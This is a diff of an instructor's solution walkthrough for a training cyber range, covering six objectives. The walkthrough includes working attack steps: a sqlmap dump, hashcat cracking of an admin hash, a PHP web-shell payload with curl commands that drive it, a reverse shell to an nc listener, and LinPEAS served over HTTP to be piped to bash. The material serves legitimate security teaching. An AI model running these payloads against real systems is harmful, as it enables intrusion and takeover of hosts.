@@ -360,9 +360,10 @@ host to pivot to.</p>
   <text class="t-mono" x="374" y="116" font-weight="700" font-size="16" fill="#E8A317">console</text>
   <text x="374" y="134" font-size="10.5" fill="#7E8A97">Debian box · one per student</text>
   <line x1="374" y1="146" x2="552" y2="146" stroke="#2A313C"/>
-  <text x="374" y="166" font-size="10.5" fill="#F4F1EA">Toolset preloaded:</text>
-  <text class="t-mono" x="374" y="184" font-size="10" fill="#B9C2CC">nmap · sqlmap · hashcat</text>
-  <text class="t-mono" x="374" y="200" font-size="10" fill="#B9C2CC">dirsearch · hashcat · LinPEAS</text>
+  <text x="374" y="162" font-size="10.5" fill="#F4F1EA">Toolset preloaded:</text>
+  <text class="t-mono" x="374" y="178" font-size="10" fill="#B9C2CC">nmap · curl · dirsearch</text>
+  <text class="t-mono" x="374" y="192" font-size="10" fill="#B9C2CC">sqlmap · hashcat · nc</text>
+  <text class="t-mono" x="374" y="206" font-size="10" fill="#B9C2CC">python3 · LinPEAS</text>
   <text x="374" y="220" font-size="10.5" fill="#7E8A97">reverse shells land here</text>
 
   <!-- arrow console->target -->
@@ -434,24 +435,24 @@ request during the daily labs, and withhold them entirely during the live-fire.<
 </ul>
 <hr />
 <h2 id="7-solution-walkthrough">7. Solution walkthrough</h2>
-<p>Commands assume the <strong>range host</strong> (<code>localhost</code>); from the console box use <code>target</code>.
+<p>Commands assume the <strong>range host</strong> (<code>localhost</code>); from the console box use <code>target</code>. The exceptions are <code>sqlmap</code>, <code>hashcat</code> and <code>dirsearch</code>: they are installed only in the console box image, so run those three from a console box against <code>target</code>, not on the range host.
 Each objective lists both the Training flag (<code>OTR-N{...}</code>) and the LFX flag.</p>
 <h3 id="obj-1-reconnaissance-flag1">OBJ 1: Reconnaissance → <code>FLAG1</code></h3>
-<pre><code class="language-bash">curl -s http://localhost:80 | grep -i otr             # HTML comment at page bottom
+<pre><code class="language-bash">curl -s http://localhost:80 | grep -o '&lt;!--.*--&gt;'      # HTML comment at page bottom
 curl -sI http://localhost:80 | grep -i X-Powered-By   # version-leaking header (no flag)
 curl -s http://localhost:8080 | grep -i maintenance   # the second service (hosts the panel)
 </code></pre>
 <ul>
-<li>Training: <code>OTR-1{bf09...}</code> · LFX: <code>GRID:38.8977N,77.0365W//CALLSIGN:NIGHTJACKAL</code></li>
+<li>Training: <code>OTR-1{bf09...}</code> · LFX: <code>GRID:…//CALLSIGN:…</code></li>
 <li><em>Lesson:</em> read page source and headers; scan all ports, not just 80/443.</li>
 </ul>
 <h3 id="obj-2-web-enumeration-flag2">OBJ 2: Web enumeration → <code>FLAG2</code></h3>
 <pre><code class="language-bash"># from the console box, content discovery against :8080 reveals /administrator/
 dirsearch -u http://target:8080/ -w /usr/share/wordlists/common.txt
-curl -s http://localhost:8080/administrator/ | grep -i otr
+curl -s http://localhost:8080/administrator/ | grep -o '&lt;center&gt;&lt;p&gt;.*&lt;/p&gt;'
 </code></pre>
 <ul>
-<li>Training: <code>OTR-2{eb75...}</code> · LFX: <code>C2-PORTAL//OVERLORD-ACTUAL</code></li>
+<li>Training: <code>OTR-2{eb75...}</code> · LFX: <code>C2-PORTAL//…</code></li>
 <li><em>Lesson:</em> unlinked ≠ protected; enumerate directories.</li>
 </ul>
 <h3 id="obj-3-sql-injection-flag3">OBJ 3: SQL injection → <code>FLAG3</code></h3>
@@ -461,7 +462,7 @@ sqlmap -u &quot;http://localhost:80/detail.php?id=1&quot; -D administrator --dum
 </code></pre>
 <p>Dumps <code>administrator.users</code> (the admin hash) and <code>administrator.flag</code> (the flag).</p>
 <ul>
-<li>Training: <code>OTR-3{9fce...}</code> · LFX: <code>EXFIL-MANIFEST//BLACKVAULT-DELTA</code></li>
+<li>Training: <code>OTR-3{9fce...}</code> · LFX: <code>EXFIL-MANIFEST//…</code></li>
 <li><em>Lesson:</em> unparameterized input → full database compromise (CWE-89). Fix with prepared statements.</li>
 </ul>
 <h3 id="obj-4-password-cracking-and-access-flag4">OBJ 4: Password cracking and access → <code>FLAG4</code></h3>
@@ -472,20 +473,23 @@ hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt
 <p>Cracks to <strong><code>P@ssw0rd!</code></strong> (rockyou line ~2,106,043). Log in at <code>/administrator/</code>
 (<code>admin</code> / <code>P@ssw0rd!</code>); the panel shows the flag.</p>
 <ul>
-<li>Training: <code>OTR-4{e77a...}</code> · LFX: <code>OPER-CRED//svc_admin:Pyongyang2026</code></li>
+<li>Training: <code>OTR-4{e77a...}</code> · LFX: <code>OPER-CRED//…</code></li>
 <li><em>Lesson:</em> fast unsalted hashes fall to wordlists (CWE-916). Use bcrypt or Argon2.</li>
 </ul>
 <h3 id="obj-5-foothold-via-web-shell-flag5-user">OBJ 5: Foothold via web shell → <code>FLAG5</code> (user)</h3>
 <p>The admin <strong>"Add Book"</strong> form takes the filename extension without validation.</p>
 <pre><code class="language-php">&lt;?php system($_GET[&quot;c&quot;]); ?&gt;
 </code></pre>
-<p>Upload it, then find it under <code>/administrator/uploads/&lt;md5&gt;.php</code>. Open the book's
-broken cover image to get the path:</p>
+<p>Upload it. The new book is added to the <strong>port-80 catalog</strong>, not to the admin host:
+open <code>http://localhost:80/</code>, take the last row, and read the cover image's URL out of the
+page source. That URL is the shell's path on 8080. The stored URL is built from the address
+you connected to, so drive the panel from the address your students use, or the path it hands
+back will say <code>localhost</code>.</p>
 <pre><code class="language-bash">curl &quot;http://localhost:8080/administrator/uploads/HASH.php?c=id&quot;                 # -&gt; www-data
 curl &quot;http://localhost:8080/administrator/uploads/HASH.php?c=cat%20/flag/user.txt&quot;
 </code></pre>
 <ul>
-<li>Training: <code>OTR-5{e284...}</code> · LFX: <code>FOOTHOLD//GHILLIE-7-CONFIRMED</code></li>
+<li>Training: <code>OTR-5{e284...}</code> · LFX: <code>FOOTHOLD//…</code></li>
 <li><em>Lesson:</em> unrestricted upload → RCE (CWE-434). Validate type and content; store outside the webroot; no execution in upload directories.</li>
 </ul>
 <h3 id="obj-6-privilege-escalation-to-root-flag6-root">OBJ 6: Privilege escalation to root → <code>FLAG6</code> (root)</h3>
@@ -493,7 +497,9 @@ curl &quot;http://localhost:8080/administrator/uploads/HASH.php?c=cat%20/flag/us
 (compiled from <code>range/target/src/suid-helper.c</code>: <code>setgid(0); setuid(0);
 execl("/bin/bash", …)</code>) grants root.</p>
 <p>Get a stable shell first (a reverse shell from the web shell to a <code>nc -lvnp 4444</code>
-listener on the console box), then find and run the helper:</p>
+listener on the console box; the URL-encoded payload is on deck 3.2, and it uses bash's own
+<code>/dev/tcp</code> because the target ships no netcat and no python3), then find and run the
+helper:</p>
 <pre><code class="language-bash"># on the console box: serve LinPEAS to the target
 cd /opt &amp;&amp; python3 -m http.server 8000
 # in your shell on the target (pipe to bash, not sh: /bin/sh here is dash)
@@ -506,7 +512,7 @@ cat /flag/root.txt
 nothing. Through the plain web shell, pipe instead: <code>echo id | /bin/bahs</code> returns
 <code>uid=0</code>. The stable shell is still the better habit, and it is what LinPEAS needs.</p>
 <ul>
-<li>Training: <code>OTR-6{74ac...}</code> · LFX: <code>ROOT-AUTH//LAUNCH-CODE:DELTA-9-9-ZULU-CHARLIE</code></li>
+<li>Training: <code>OTR-6{74ac...}</code> · LFX: <code>ROOT-AUTH//…</code></li>
 <li><em>Lesson:</em> audit SUID/SGID binaries, a classic local privesc vector (CWE-250, CWE-732).</li>
 </ul>
 <h3 id="optional-defender-reflection-lesson-35-no-flag">Optional: Defender Reflection (lesson 3.5, no flag)</h3>
@@ -547,40 +553,42 @@ request first so there is something of theirs to find.</p>
 <td>1</td>
 <td>Recon, page source</td>
 <td><code>OTR-1{bf09...}</code></td>
-<td><code>GRID:38.8977N,77.0365W//CALLSIGN:NIGHTJACKAL</code></td>
+<td><code>GRID:…//CALLSIGN:…</code></td>
 </tr>
 <tr>
 <td>2</td>
 <td>Web enum, admin panel</td>
 <td><code>OTR-2{eb75...}</code></td>
-<td><code>C2-PORTAL//OVERLORD-ACTUAL</code></td>
+<td><code>C2-PORTAL//…</code></td>
 </tr>
 <tr>
 <td>3</td>
 <td>SQLi, DB extraction</td>
 <td><code>OTR-3{9fce...}</code></td>
-<td><code>EXFIL-MANIFEST//BLACKVAULT-DELTA</code></td>
+<td><code>EXFIL-MANIFEST//…</code></td>
 </tr>
 <tr>
 <td>4</td>
 <td>Password cracking → login</td>
 <td><code>OTR-4{e77a...}</code></td>
-<td><code>OPER-CRED//svc_admin:Pyongyang2026</code></td>
+<td><code>OPER-CRED//…</code></td>
 </tr>
 <tr>
 <td>5</td>
 <td>Foothold, user flag</td>
 <td><code>OTR-5{e284...}</code></td>
-<td><code>FOOTHOLD//GHILLIE-7-CONFIRMED</code></td>
+<td><code>FOOTHOLD//…</code></td>
 </tr>
 <tr>
 <td>6</td>
 <td>Root, SUID privesc</td>
 <td><code>OTR-6{74ac...}</code></td>
-<td><code>ROOT-AUTH//LAUNCH-CODE:DELTA-9-9-ZULU-CHARLIE</code></td>
+<td><code>ROOT-AUTH//…</code></td>
 </tr>
 </tbody>
 </table>
+<p>LFX values are shown in the same shortened form as the Training values; the full
+strings are in <code>range/docker-compose.lfx.yml</code>.</p>
 <p>Flags are env-injected from <code>range/range.conf</code> (Training) or <code>range/docker-compose.lfx.yml</code>
 (LFX); switching profiles never edits source.</p>
 <hr />
@@ -601,9 +609,9 @@ Objective 4 is impossible. The run cleans up after itself.</p>
 <p>Manual version (Training profile; LFX returns intel-style flags):</p>
 <ul>
 <li>[ ] <code>docker ps</code> shows <strong>target</strong> running, and <code>console-1</code> alongside it</li>
-<li>[ ] <code>curl -s http://localhost:80 | grep OTR-1</code> → flag 1 (HTML comment)</li>
+<li>[ ] <code>curl -s http://localhost:80 | grep -o '&lt;!--.*--&gt;'</code> → flag 1 (HTML comment)</li>
 <li>[ ] <code>curl -s http://localhost:8080 | grep -i maintenance</code> → second service up</li>
-<li>[ ] <code>curl -s http://localhost:8080/administrator/ | grep OTR-2</code> → flag 2</li>
+<li>[ ] <code>curl -s http://localhost:8080/administrator/ | grep -o '&lt;center&gt;&lt;p&gt;.*&lt;/p&gt;'</code> → flag 2</li>
 <li>[ ] <code>curl -s "http://localhost:80/detail.php?id=1'" | grep -i "SQL syntax"</code> → SQLi error</li>
 <li>[ ] <code>sqlmap -u "http://localhost:80/detail.php?id=1" -D administrator --dump --batch</code> → flag 3 + admin hash</li>
 <li>[ ] Crack MD5 <code>8a24367a1f46c141048752f2d5bbd14b</code> → <code>P@ssw0rd!</code>; log in → flag 4</li>
@@ -777,7 +785,7 @@ breach the public app → pull the database and crack the operator's password �
 foothold, then root → recover the final flag. Expect injects (not briefed in
 advance); students keep working the objective and record every recovered flag.</p>
 <p>Announce the time hack at the brief: <strong>3 h 30 m</strong> capture window.</p>
-<p><strong>After-Action Review (hotwash).</strong> Run immediately after the time hack:</p>
+<p><strong>After-Action Review (hotwash).</strong> Run it after the withdrawal and the reset block, at the time §5.6 of the Course Overview sets:</p>
 <ol>
 <li>What was the mission, and what actually happened (facts and timeline)?</li>
 <li>Per objective: what went well, what was hard, where did people stall?</li>
